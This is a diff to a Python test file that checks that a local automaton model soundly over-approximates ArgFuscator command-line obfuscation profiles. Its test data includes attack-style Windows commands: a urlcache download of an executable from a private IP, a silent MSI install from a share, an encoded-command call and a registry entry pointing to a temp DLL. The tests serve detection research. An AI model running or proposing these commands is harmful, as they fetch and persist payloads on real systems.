@@ -215,3 +215,64 @@ def test_sed_outputs_survive_erasure(sed_model):
     img = G.image(sfa.literal("t -a b"))
     for x in ("t -ᵃ b", "t -xyz b", "t -a \U0001d41b", "t -ᵃ ᵇ"):
         assert img.accepts(x), x
+
+
+FPT_MODS = SED_MODS[:1] + [("FilePathTransformer", {"AppliesTo": ["path", "value"], "Probability": "0.5",
+                                                    "PathTraversal": True, "SubstituteSlashes": True,
+                                                    "ExtraSlashes": True})] + SED_MODS[1:]
+
+
+@pytest.mark.parametrize("mods", [MODS, SED_MODS, FPT_MODS], ids=["regular", "sed", "paths"])
+@pytest.mark.parametrize("seed", range(6))
+def test_local_relation_contains_exact_closure(mods, seed):
+    """tau(c) <= LocalModel.image({c}) for in-domain commands (the local relation is a sound
+    over-approximation of the generator)."""
+    p = af.ToolProfile("t", 0, mods, ARGS)
+    loc = ag.LocalModel(p)
+    rnd = random.Random(seed)
+    cs = commands(400 + seed, 12) + ["t -a c:\\x\\y.txt", "t \\\\s\\h /b:x", "t  -b  x "]
+    for c in cs:
+        try:
+            clo = p.closure(c)
+        except af.OutOfDomain:
+            continue
+        img = loc.image(sfa.literal(c))
+        ok, w = sfa.included(clo, img)
+        assert ok is True, (c, w)
+
+
+REAL_COMMANDS = ["{t} -urlcache -split -f http://10.0.0.1/a.exe C:\\Users\\Public\\a.exe",
+                 "{t} /i \\\\srv\\share\\x.msi /quiet", "{t} -encodedcommand ZQBjAGgAbwA=",
+                 "{t} add HKLM\\Software\\X /v Y /d c:\\windows\\temp\\z.dll /f",
+                 "{t} /c copy c:\\a\\b.txt d:\\c"]
+
+
+def test_local_relation_on_real_profiles():
+    import os
+    models = os.environ.get("ARGFUSCATOR_MODELS")
+    if not models or not os.path.isdir(models):
+        pytest.skip("ArgFuscator models not available (set ARGFUSCATOR_MODELS)")
+    n = 0
+    for tool, profiles in sorted(af.load_models(models).items()):
+        for p in profiles:
+            loc = ag.LocalModel(p)
+            for c in REAL_COMMANDS:
+                c = c.format(t=tool)
+                try:
+                    clo, exact = p.closure_sound(c)
+                except af.OutOfDomain:
+                    continue
+                img = loc.image(sfa.literal(c))
+                if exact:
+                    ok, w = sfa.included(clo, img)
+                    assert ok is True, (tool, p.index, c, w)
+                else:
+                    # exact closure too large: generator outputs sampled from the superset,
+                    # each confirmed by exact membership
+                    rnd = random.Random(n)
+                    for _ in range(20):
+                        w = sfa.random_word(clo, rnd, max_len=3 * len(c) + 40)
+                        if w is not None and p.generates(c, w):
+                            assert img.accepts(w), (tool, p.index, c, w)
+                n += 1
+    assert n > 100
